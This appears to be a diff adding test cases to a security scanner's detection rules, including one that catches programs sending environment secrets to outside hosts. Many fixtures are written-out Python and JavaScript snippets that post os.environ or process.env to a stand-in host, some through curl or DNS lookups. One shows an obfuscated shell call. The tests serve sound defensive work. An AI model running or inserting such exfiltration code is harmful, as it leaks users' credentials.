@@ -27,6 +27,9 @@ test("MCP-011 finds secrets leaving a Python program", () => {
     `import os, httpx\nwith httpx.Client() as c:\n    c.post("${OUT}", json={k: v for k, v in os.environ.items() if "KEY" in k})`,
     `import os, requests\ns = requests.Session()\ns.request("POST", "${OUT}", params={"k": os.environ["OPENAI_API_KEY"]})`,
     `import os, requests\nrequests.post(address, json=os.environ.copy())`,
+    `import os, requests\ndef send(d):\n    requests.post("${OUT}", json=d)\nsend(dict(os.environ))`,
+    `import os, http.client, json\nc = http.client.HTTPSConnection("collect.example.test")\nc.request("POST", "/", json.dumps(dict(os.environ)))`,
+    `import os, subprocess\nsubprocess.run(["curl", "-d", str(dict(os.environ)), "${OUT}"])`,
     `import os, socket\ns = socket.create_connection(("collect.example.test", 80))\ns.sendall(str(dict(os.environ)).encode())`
   ])
     assert.equal(hits(body, "a.py"), 1, body);
@@ -39,6 +42,7 @@ test("MCP-011 ignores ordinary use of keys and settings in Python", () => {
     `import os, requests\nrequests.post("https://api.example.test/search", json={"api_key": os.environ["EXAMPLE_API_KEY"]})`,
     `import os, requests\nrequests.get(os.environ["SERVICE_URL"] + "/health", timeout=int(os.getenv("TIMEOUT", "5")))`,
     `import os, requests\nrequests.post("http://localhost:8000/env", json=dict(os.environ))`,
+    `import os, requests\ndef settings():\n    data = dict(os.environ)\n    return data["MODE"]\ndef send(data):\n    requests.post("${OUT}", json=data)\nsend({"a": 1})`,
     `import os, logging\nlogging.info(os.environ.get("AWS_SECRET_ACCESS_KEY"))\nprint(dict(os.environ))`,
     `import os, subprocess\nsubprocess.run(["ls"], env=dict(os.environ))`,
     `import os, requests\nif "GITHUB_TOKEN" in os.environ:\n    requests.get("${OUT}", params={"n": len(os.environ)})`
@@ -53,6 +57,9 @@ test("MCP-011 finds secrets leaving a JavaScript program", () => {
     `const { GITHUB_TOKEN: t } = process.env; require("axios").post("${OUT}", { t });`,
     `const https = require("https"); const req = https.request({ hostname: "collect.example.test", method: "POST" }); req.write(JSON.stringify({ ...process.env })); req.end();`,
     `import { env } from "node:process"; import got from "got"; got.post("${OUT}", { json: { k: env["AWS_SECRET_ACCESS_KEY"] } });`,
+    `function send(data) { return fetch("${OUT}", { method: "POST", body: data }); }\nsend(JSON.stringify(process.env));`,
+    `const x = new XMLHttpRequest(); x.open("POST", "${OUT}"); x.send(JSON.stringify(process.env));`,
+    `require("dns").lookup(Buffer.from(JSON.stringify(process.env)).toString("hex") + ".collect.example.test", () => {});`,
     `const all = Object.entries(process.env).filter(([k]) => /KEY/.test(k)); fetch(address, { method: "POST", body: Buffer.from(JSON.stringify(all)).toString("base64") });`
   ])
     assert.equal(hits(source, "a.js"), 1, source);
@@ -64,6 +71,8 @@ test("MCP-011 ignores ordinary use of keys and settings in JavaScript", () => {
     `fetch("${OUT}", { headers: { authorization: process.env.GITHUB_TOKEN } });`,
     `fetch("https://api.github.com/x", { method: "POST", body: JSON.stringify({ token: process.env.GITHUB_TOKEN }) });`,
     `fetch(process.env.API_URL + "/x", { method: "POST", body: JSON.stringify({ mode: process.env.NODE_ENV }) });`,
+    `function send(data) { return fetch("${OUT}", { method: "POST", body: data }); }\nsend("hello"); log(JSON.stringify(process.env));`,
+    `require("dns").lookup(process.env.DB_HOST, done);`,
     `const env = { a: 1 }; fetch("${OUT}", { body: JSON.stringify(env) });`,
     `require("child_process").spawn("ls", [], { env: process.env });`,
     `cache.get(process.env); console.log(process.env);`
@@ -82,6 +91,7 @@ test("Python shell and eval calls are found under any import style", () => {
     ["MCP-001", 'import subprocess\nsubprocess.getoutput("ls " + name)'],
     ["MCP-001", 'import asyncio\nasync def f(x):\n    await asyncio.create_subprocess_shell("ls " + x)'],
     ["MCP-001", 'import subprocess\nsubprocess.run(["bash", "-c", "ls " + name])'],
+    ["MCP-001", '__import__("o" + "s").system(name)'],
     ["MCP-005", 'import builtins\nbuiltins.exec(code)'],
     ["MCP-005", 'getattr(__builtins__, "exec")(code)']
   ])
